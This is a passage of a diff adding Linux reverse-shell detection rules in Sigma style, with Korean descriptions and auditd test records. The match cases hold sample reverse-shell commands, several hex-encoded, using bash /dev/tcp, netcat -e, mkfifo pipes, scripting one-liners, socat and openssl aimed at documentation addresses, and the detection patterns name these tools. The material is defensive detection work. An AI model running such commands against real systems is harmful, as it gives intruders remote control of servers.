+        type=SYSCALL msg=audit(1764706189.027:8027): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8027 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=6D656D66643A202864656C65746564 exe=2F6D656D66643A202864656C6574656429 key="exec"
+        type=EXECVE msg=audit(1764706189.027:8027): argc=1 a0="x"
+        type=CWD msg=audit(1764706189.027:8027): cwd="/tmp"
+        type=PATH msg=audit(1764706189.027:8027): item=0 name=2F6D656D66643A202864656C6574656429 inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706189.027:8027):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706196.028:8028): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8028 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=2E6B202864656C6574656429 exe=2F746D702F2E6B202864656C6574656429 key="exec"
+        type=EXECVE msg=audit(1764706196.028:8028): argc=1 a0="kworker"
+        type=CWD msg=audit(1764706196.028:8028): cwd="/tmp"
+        type=PATH msg=audit(1764706196.028:8028): item=0 name=2F746D702F2E6B202864656C6574656429 inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706196.028:8028):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706203.029:8029): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8029 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="nginx" exe="/usr/sbin/nginx" key="exec"
+        type=EXECVE msg=audit(1764706203.029:8029): argc=4 a0="/usr/sbin/nginx" a1="-g" a2="daemon" a3="on;"
+        type=CWD msg=audit(1764706203.029:8029): cwd="/root"
+        type=PATH msg=audit(1764706203.029:8029): item=0 name="/usr/sbin/nginx" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706203.029:8029):
+- key: lnx-dev-tcp-reverse-shell
+  title: bash /dev/tcp 를 이용한 역방향 셸
+  description: bash 의 /dev/tcp 기능으로 외부와 연결한 뒤 입출력(0>&1, >&) 을 넘겼다. 침입자가 서버를 원격 조종하기 위한 리버스 셸의 대표적인 형태다.
+  level: high
+  tags: [attack.execution, attack.t1059.004]
+  detection:
+    sel:
+      CommandLine|contains: [/dev/tcp/, /dev/udp/]
+    sel_r:
+      CommandLine|contains: [0>&1, '>&0', <&3, <&196, exec 3<>, exec 5<>, ' -i ']
+    condition: sel and sel_r
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706210.030:8030): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8030 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" key="exec"
+        type=EXECVE msg=audit(1764706210.030:8030): argc=3 a0="bash" a1="-c" a2=62617368202D69203E26202F6465762F7463702F3230332E302E3131332E352F2E2E2E20303E2631
+        type=CWD msg=audit(1764706210.030:8030): cwd="/root"
+        type=PATH msg=audit(1764706210.030:8030): item=0 name="/usr/bin/bash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706210.030:8030):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706217.031:8031): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8031 auid=4294967295 uid=33 gid=33 euid=33 suid=33 fsuid=33 egid=33 sgid=33 fsgid=33 tty=(none) ses=4294967295 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706217.031:8031): argc=3 a0="sh" a1="-c" a2=6578656320353C3E2F6465762F7463702F3139382E35312E3130302E372F2E2E2E3B2E2E2E
+        type=CWD msg=audit(1764706217.031:8031): cwd="/var/www/html"
+        type=PATH msg=audit(1764706217.031:8031): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706217.031:8031):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706224.032:8032): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8032 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" key="exec"
+        type=EXECVE msg=audit(1764706224.032:8032): argc=3 a0="bash" a1="-c" a2=6563686F203E202F6465762F7463702F3132372E302E302E312F35343332202626206563686F206F70656E
+        type=CWD msg=audit(1764706224.032:8032): cwd="/root"
+        type=PATH msg=audit(1764706224.032:8032): item=0 name="/usr/bin/bash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706224.032:8032):
+- key: lnx-nc-exec-shell
+  title: netcat 으로 셸을 연결 (-e/-c 옵션)
+  description: nc/ncat 의 -e 또는 -c 옵션으로 셸을 네트워크 연결에 붙였다. 원격에서 서버를 조종하는 백도어·리버스 셸이다.
+  level: high
+  tags: [attack.execution, attack.t1059.004]
+  detection:
+    sel:
+      Image|endswith: [/nc, /ncat, /netcat, /nc.openbsd, /nc.traditional, /busybox]
+    sel_e:
+      CommandLine|contains: [' -e /bin/', ' -e sh', ' -e bash', ' -c /bin/', ' -c sh', ' -c bash', --exec, --sh-exec]
+    condition: sel and sel_e
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706231.033:8033): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8033 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="nc.traditional" exe="/usr/bin/nc.traditional" key="exec"
+        type=EXECVE msg=audit(1764706231.033:8033): argc=5 a0="nc" a1="203.0.113.5" a2="..." a3="-e" a4="/bin/sh"
+        type=CWD msg=audit(1764706231.033:8033): cwd="/root"
+        type=PATH msg=audit(1764706231.033:8033): item=0 name="/usr/bin/nc.traditional" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706231.033:8033):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706238.034:8034): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8034 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="ncat" exe="/usr/bin/ncat" key="exec"
+        type=EXECVE msg=audit(1764706238.034:8034): argc=5 a0="ncat" a1="-lvp" a2="9001" a3="--sh-exec" a4="/bin/bash"
+        type=CWD msg=audit(1764706238.034:8034): cwd="/root"
+        type=PATH msg=audit(1764706238.034:8034): item=0 name="/usr/bin/ncat" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706238.034:8034):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706245.035:8035): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8035 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="nc.openbsd" exe="/usr/bin/nc.openbsd" key="exec"
+        type=EXECVE msg=audit(1764706245.035:8035): argc=4 a0="nc" a1="-zv" a2="192.168.10.5" a3="443"
+        type=CWD msg=audit(1764706245.035:8035): cwd="/root"
+        type=PATH msg=audit(1764706245.035:8035): item=0 name="/usr/bin/nc.openbsd" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706245.035:8035):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706252.036:8036): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8036 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="ncat" exe="/usr/bin/ncat" key="exec"
+        type=EXECVE msg=audit(1764706252.036:8036): argc=4 a0="ncat" a1="-l" a2="8080" a3="--keep-open"
+        type=CWD msg=audit(1764706252.036:8036): cwd="/root"
+        type=PATH msg=audit(1764706252.036:8036): item=0 name="/usr/bin/ncat" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706252.036:8036):
+- key: lnx-mkfifo-netcat-shell
+  title: 이름 있는 파이프(mkfifo)와 네트워크 도구로 셸 연결
+  description: mkfifo/mknod 로 만든 파이프를 nc·openssl·telnet 과 이어 셸을 연결했다. -e 옵션이 없는 nc 로 리버스 셸을 만드는 잘 알려진 방법이다.
+  level: high
+  tags: [attack.execution, attack.t1059.004]
+  detection:
+    sel:
+      CommandLine|contains: [mkfifo, mknod]
+    sel_n:
+      CommandLine|contains: ['nc ', 'ncat ', 'netcat ', s_client, 'telnet ']
+    sel_sh:
+      CommandLine|contains: [sh -i, /bin/sh, /bin/bash, bash -i]
+    condition: all of sel*
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706259.037:8037): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8037 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706259.037:8037): argc=3 a0="sh" a1="-c" a2=6D6B6669666F202F746D702F663B636174202F746D702F667C2F62696E2F7368202D69202E2E2E7C6E63203230332E302E3131332E35202E2E2E203E2F746D702F66
+        type=CWD msg=audit(1764706259.037:8037): cwd="/root"
+        type=PATH msg=audit(1764706259.037:8037): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706259.037:8037):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706266.038:8038): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8038 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706266.038:8038): argc=3 a0="sh" a1="-c" a2=6D6B6669666F202F746D702F6261636B75702E7069706520262620677A6970203C202F746D702F6261636B75702E70697065203E202F6261636B75702F64622E677A
+        type=CWD msg=audit(1764706266.038:8038): cwd="/root"
+        type=PATH msg=audit(1764706266.038:8038): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706266.038:8038):
+- key: lnx-python-socket-shell
+  title: python 한 줄 명령으로 네트워크 셸 연결
+  description: python -c 안에서 socket 으로 외부에 연결하고 dup2·pty·subprocess 로 셸을 붙였다. 리버스 셸을 만드는 대표적인 한 줄 명령이다.
+  level: high
+  tags: [attack.execution, attack.t1059.006]
+  detection:
+    sel: {Image|contains: /python, CommandLine|contains: ' -c '}
+    sel_s: {CommandLine|contains: socket}
+    sel_x:
+      CommandLine|contains: [dup2(, pty.spawn, subprocess, os.system(]
+    condition: all of sel*
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706273.039:8039): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8039 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="python3.10" exe="/usr/bin/python3.10" key="exec"
+        type=EXECVE msg=audit(1764706273.039:8039): argc=3 a0="python3" a1="-c" a2=696D706F727420736F636B65742C6F732C7074793B733D736F636B65742E736F636B657428293B732E636F6E6E656374282E2E2E293B6F732E64757032282E2E2E293B7074792E737061776E282E2E2E29
+        type=CWD msg=audit(1764706273.039:8039): cwd="/root"
+        type=PATH msg=audit(1764706273.039:8039): item=0 name="/usr/bin/python3.10" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706273.039:8039):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706280.040:8040): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8040 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="python3.10" exe="/usr/bin/python3.10" key="exec"
+        type=EXECVE msg=audit(1764706280.040:8040): argc=3 a0="python3" a1="-c" a2=696D706F727420736F636B65743B207072696E7428736F636B65742E676574686F73746E616D65282929
+        type=CWD msg=audit(1764706280.040:8040): cwd="/root"
+        type=PATH msg=audit(1764706280.040:8040): item=0 name="/usr/bin/python3.10" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706280.040:8040):
+- key: lnx-perl-socket-shell
+  title: perl 한 줄 명령으로 네트워크 셸 연결
+  description: perl -e 에서 Socket/IO::Socket 으로 외부에 연결하고 STDIN 을 넘기거나 exec 로 셸을 띄웠다. 리버스 셸 한 줄 명령이다.
+  level: high
+  tags: [attack.execution, attack.t1059]
+  detection:
+    sel: {Image|endswith: /perl, CommandLine|contains: Socket}
+    sel_x:
+      CommandLine|contains: [exec, STDIN, system(]
+    condition: sel and sel_x
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706287.041:8041): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8041 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="perl" exe="/usr/bin/perl" key="exec"
+        type=EXECVE msg=audit(1764706287.041:8041): argc=4 a0="perl" a1="-MIO::Socket" a2="-e" a3="$c=IO::Socket::INET->new(...);STDIN->fdopen(...);..."
+        type=CWD msg=audit(1764706287.041:8041): cwd="/root"
+        type=PATH msg=audit(1764706287.041:8041): item=0 name="/usr/bin/perl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706287.041:8041):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706294.042:8042): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8042 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="perl" exe="/usr/bin/perl" key="exec"
+        type=EXECVE msg=audit(1764706294.042:8042): argc=4 a0="perl" a1="-MSocket" a2="-e" a3=7072696E7420696E65745F6E746F6128696E65745F61746F6E28276578616D706C652E636F6D272929
+        type=CWD msg=audit(1764706294.042:8042): cwd="/root"
+        type=PATH msg=audit(1764706294.042:8042): item=0 name="/usr/bin/perl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706294.042:8042):
+- key: lnx-php-fsockopen-shell
+  title: php 한 줄 명령으로 네트워크 셸 연결
+  description: php -r 에서 fsockopen 으로 외부에 연결하고 exec·proc_open 등으로 셸을 실행했다. 웹 서버에 있는 php 로 리버스 셸을 여는 수법이다.
+  level: high
+  tags: [attack.execution, attack.t1059]
+  detection:
+    sel: {Image|contains: /php, CommandLine|contains: fsockopen}
+    sel_x:
+      CommandLine|contains: [exec(, proc_open(, shell_exec(, system(, passthru(, popen(]
+    condition: sel and sel_x
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706301.043:8043): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8043 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="php8.1" exe="/usr/bin/php8.1" key="exec"
+        type=EXECVE msg=audit(1764706301.043:8043): argc=3 a0="php" a1="-r" a2="$s=fsockopen(...);exec(...);"
+        type=CWD msg=audit(1764706301.043:8043): cwd="/root"
+        type=PATH msg=audit(1764706301.043:8043): item=0 name="/usr/bin/php8.1" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706301.043:8043):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706308.044:8044): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8044 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="php8.1" exe="/usr/bin/php8.1" key="exec"
+        type=EXECVE msg=audit(1764706308.044:8044): argc=3 a0="php" a1="-r" a2=7661725F64756D702866736F636B6F70656E28273132372E302E302E31272C203633373929293B
+        type=CWD msg=audit(1764706308.044:8044): cwd="/root"
+        type=PATH msg=audit(1764706308.044:8044): item=0 name="/usr/bin/php8.1" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706308.044:8044):
+- key: lnx-ruby-socket-shell
+  title: ruby 한 줄 명령으로 네트워크 셸 연결
+  description: ruby -e 에서 TCPSocket 으로 연결하고 exec/spawn/IO.popen 으로 셸을 붙였다. 리버스 셸 한 줄 명령이다.
+  level: high
+  tags: [attack.execution, attack.t1059]
+  detection:
+    sel: {Image|contains: /ruby, CommandLine|contains: TCPSocket}
+    sel_x:
+      CommandLine|contains: [exec, spawn, popen, system]
+    condition: sel and sel_x
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706315.045:8045): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8045 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="ruby3.0" exe="/usr/bin/ruby3.0" key="exec"
+        type=EXECVE msg=audit(1764706315.045:8045): argc=4 a0="ruby" a1="-rsocket" a2="-e" a3="c=TCPSocket.new(...);exec(...)"
+        type=CWD msg=audit(1764706315.045:8045): cwd="/root"
+        type=PATH msg=audit(1764706315.045:8045): item=0 name="/usr/bin/ruby3.0" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706315.045:8045):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706322.046:8046): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8046 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="ruby3.0" exe="/usr/bin/ruby3.0" key="exec"
+        type=EXECVE msg=audit(1764706322.046:8046): argc=4 a0="ruby" a1="-rsocket" a2="-e" a3=7020544350536F636B65742E676574686F737462796E616D6528276578616D706C652E636F6D2729
+        type=CWD msg=audit(1764706322.046:8046): cwd="/root"
+        type=PATH msg=audit(1764706322.046:8046): item=0 name="/usr/bin/ruby3.0" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706322.046:8046):
+- key: lnx-socat-exec-shell
+  title: socat 으로 셸을 네트워크에 연결
+  description: socat 의 EXEC/SYSTEM 주소로 셸을 TCP 연결에 붙였다. 완전한 대화형 리버스 셸을 만들 때 쓰는 방식이다.
+  level: high
+  tags: [attack.execution, attack.t1059.004]
+  detection:
+    sel: {Image|endswith: /socat}
+    sel_e:
+      CommandLine|contains: ['exec:', 'EXEC:', 'system:', 'SYSTEM:']
+    sel_sh:
+      CommandLine|contains: [sh, bash]
+    condition: all of sel*
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706329.047:8047): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8047 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="socat" exe="/usr/bin/socat" key="exec"
+        type=EXECVE msg=audit(1764706329.047:8047): argc=3 a0="socat" a1="TCP:203.0.113.5:..." a2="EXEC:/bin/bash,..."
+        type=CWD msg=audit(1764706329.047:8047): cwd="/root"
+        type=PATH msg=audit(1764706329.047:8047): item=0 name="/usr/bin/socat" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706329.047:8047):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706336.048:8048): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8048 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="socat" exe="/usr/bin/socat" key="exec"
+        type=EXECVE msg=audit(1764706336.048:8048): argc=3 a0="socat" a1="TCP-LISTEN:8080,fork" a2="TCP:127.0.0.1:80"
+        type=CWD msg=audit(1764706336.048:8048): cwd="/root"
+        type=PATH msg=audit(1764706336.048:8048): item=0 name="/usr/bin/socat" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706336.048:8048):
+- key: lnx-openssl-client-pipe-shell
+  title: openssl 암호화 연결에 셸을 연결
+  description: openssl s_client 연결의 입출력을 셸로 이었다. 탐지를 피하려 암호화된 통로로 리버스 셸을 만드는 수법이다.
+  level: high
+  tags: [attack.execution, attack.command_and_control, attack.t1059.004, attack.t1573]
+  detection:
+    sel: {CommandLine|contains: s_client}
+    sel_sh:
+      CommandLine|contains: ['|sh', '| sh', '|bash', '| bash', '|/bin/sh', '| /bin/sh', '|/bin/bash', '| /bin/bash', '| sudo sh', '| sudo bash', '|dash', '| dash', /bin/sh -i, bash -i]
+    condition: sel and sel_sh
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706343.049:8049): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8049 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706343.049:8049): argc=3 a0="sh" a1="-c" a2=6F70656E73736C20735F636C69656E74202D7175696574202D636F6E6E656374203230332E302E3131332E353A2E2E2E207C202F62696E2F7368202E2E2E
+        type=CWD msg=audit(1764706343.049:8049): cwd="/root"
+        type=PATH msg=audit(1764706343.049:8049): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706343.049:8049):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706350.050:8050): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8050 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="openssl" exe="/usr/bin/openssl" key="exec"
+        type=EXECVE msg=audit(1764706350.050:8050): argc=6 a0="openssl" a1="s_client" a2="-connect" a3="example.com:443" a4="-servername" a5="example.com"
+        type=CWD msg=audit(1764706350.050:8050): cwd="/root"
+        type=PATH msg=audit(1764706350.050:8050): item=0 name="/usr/bin/openssl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706350.050:8050):
+- key: lnx-awk-inet-tcp
+  title: awk 의 네트워크 기능(/inet/tcp)으로 연결
+  description: gawk 의 /inet/tcp 특수 파일로 네트워크 연결을 열었다. 다른 도구가 없을 때 awk 로 리버스 셸을 만드는 드문 수법이다.
+  level: high
+  tags: [attack.execution, attack.t1059]
+  detection:
+    sel:
+      CommandLine|contains: [/inet/tcp/, /inet4/tcp/, /inet6/tcp/]
+    condition: sel
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706357.051:8051): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8051 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="gawk" exe="/usr/bin/gawk" key="exec"
+        type=EXECVE msg=audit(1764706357.051:8051): argc=2 a0="awk" a1=424547494E7B733D222F696E65742F7463702F302F3230332E302E3131332E352F2E2E2E223B2E2E2E7D
+        type=CWD msg=audit(1764706357.051:8051): cwd="/root"
+        type=PATH msg=audit(1764706357.051:8051): item=0 name="/usr/bin/gawk" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706357.051:8051):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706364.052:8052): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8052 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="gawk" exe="/usr/bin/gawk" key="exec"
+        type=EXECVE msg=audit(1764706364.052:8052): argc=4 a0="awk" a1="-F:" a2=7B7072696E742024317D a3="/etc/hostname"
+        type=CWD msg=audit(1764706364.052:8052): cwd="/root"
+        type=PATH msg=audit(1764706364.052:8052): item=0 name="/usr/bin/gawk" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706364.052:8052):
+- key: lnx-xterm-remote-display
+  title: xterm 화면을 외부 서버로 내보냄
+  description: xterm -display 로 터미널 화면을 다른 컴퓨터의 X 서버에 띄웠다. 서버에 원격 셸을 여는 오래된 리버스 셸 방식이다.
+  level: medium
+  tags: [attack.execution, attack.t1059]
+  detection:
+    sel: {Image|endswith: /xterm, CommandLine|contains: -display}
+    filter:
+      CommandLine|contains: ['-display :0', -display localhost]
+    condition: sel and not filter
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706371.053:8053): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8053 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="xterm" exe="/usr/bin/xterm" key="exec"
+        type=EXECVE msg=audit(1764706371.053:8053): argc=3 a0="xterm" a1="-display" a2="203.0.113.5:1"
+        type=CWD msg=audit(1764706371.053:8053): cwd="/root"
+        type=PATH msg=audit(1764706371.053:8053): item=0 name="/usr/bin/xterm" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706371.053:8053):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706378.054:8054): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8054 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="xterm" exe="/usr/bin/xterm" key="exec"
+        type=EXECVE msg=audit(1764706378.054:8054): argc=3 a0="xterm" a1="-display" a2=":0"
+        type=CWD msg=audit(1764706378.054:8054): cwd="/root"
